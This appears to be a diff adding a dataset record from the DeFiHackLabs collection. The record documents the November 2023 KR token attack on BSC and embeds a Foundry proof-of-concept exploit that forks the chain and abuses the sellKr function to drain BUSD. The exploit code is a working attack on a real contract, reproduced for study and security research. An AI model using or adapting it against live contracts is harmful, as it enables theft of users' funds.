@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20231101_kr",
+  "slug": "kr_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "KR",
+  "attack_date": "2023-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "KR - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~5 $ETH\n// Attacker : https://bscscan.com/address/0x835b45d38cbdccf99e609436ff38e31ac05bc502\n// Vulnerable Contract : https://bscscan.com/address/0x15b1ed79ca9d7955af3e169d7b323c4f1eeb5d12\n// Attack Tx : https://bscscan.com/tx/0x2abf871eb91d03bc8145bf2a415e79132a103ae9f2b5bbf18b8342ea9207ccd7\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IKR is IERC20 {\n    function sellKr(\n        uint256 tokenToSell\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 BNBX = IERC20(0xF662457774bb0729028EA681BB2C001790999999);\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IKR KR = IKR(0x15b1Ed79cA9D7955AF3E169d7B323c4F1eeb5D12);\n    uint256 tokenToSell;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 33_267_985 - 1);\n        vm.label(address(KR), \"KR\");\n        vm.label(address(BUSD), \"BUSD\");\n    }\n\n    function testExploit() public {\n        BUSD.transfer(address(0x000000000000000000000000000000000000dEaD), BUSD.balanceOf(address(this)));\n        emit log_named_uint(\"Attacker BUSD balance before attack\", BUSD.balanceOf(address(this)));\n        tokenToSell = KR.balanceOf(address(0xAD1e7BF0A469b7B912D2B9d766d0C93291cA2656)) * 94 / 100;\n        KR.sellKr(tokenToSell);\n        emit log_named_decimal_uint(\"Attacker BUSD balance after attack\", BUSD.balanceOf(address(this)), 18);\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-11/KR_exp.sol",
+    "is_unlisted": true
+  }
+}
